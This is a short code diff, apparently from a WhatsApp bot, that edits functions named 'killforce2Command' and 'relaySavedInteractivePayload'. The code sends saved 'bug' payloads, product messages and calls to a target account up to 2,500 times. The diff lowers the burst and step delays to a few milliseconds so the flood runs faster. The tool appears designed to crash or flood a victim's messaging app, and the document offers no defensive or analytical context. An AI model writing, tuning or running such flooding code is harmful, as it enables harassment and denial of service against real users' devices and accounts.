@@ -905,7 +905,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
             ? '1x ALL bug mixup + '
             : (batchProductInsert ? '1x mr saqib + 1x product + ' : '');
         const batchNote = batchSize > 0
-            ? ` (har 5 par emoji call, har ${batchSize} par ${batchLabel}${formatDelayRange()} delay)`
+            ? ` (har 25 par emoji call, har ${batchSize} par ${batchLabel}${formatDelayRange()} delay)`
             : '';
         await sock.sendMessage(from, {
             text: `⏳ *${label} Started* [${deliveryMode}]\n🎯 *Target:* \`${targetJid}\`\n📦 *Rounds:* ${count}x${batchNote}`
@@ -1112,7 +1112,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 
             if (i + 1 < count) {
                 const inFastBurst = fastBurstCount > 0 && (i + 1) <= fastBurstCount;
-                if (deliveryMode === 'ultra' && !hadError && (i + 1) % 5 === 0 && ultraCallInteractive) {
+                if (deliveryMode === 'ultra' && !hadError && (i + 1) % 25 === 0 && ultraCallInteractive) {
                     const callPause = getStepPause(i);
                     if (callPause > 0) await sleep(callPause);
                     try {
@@ -1219,13 +1219,13 @@ async function killforce2Command(sock, from, msg, isOwner, args = []) {
         defaultCount: 2000,
         maxCount: 2500,
         fastBurstCount: 100,
-        burstStepDelayMs: 5,
-        burstStepDelayMaxMs: 12,
+        burstStepDelayMs: 0,
+        burstStepDelayMaxMs: 3,
         batchSize: 100,
         batchDelayMs: 650,
         batchDelayMaxMs: 1200,
-        stepDelayMs: 12,
-        stepDelayMaxMs: 25,
+        stepDelayMs: 4,
+        stepDelayMaxMs: 10,
         relayTimeoutMs: 4500,
         batchProductInsert: true,
         batchMixupAll: true,
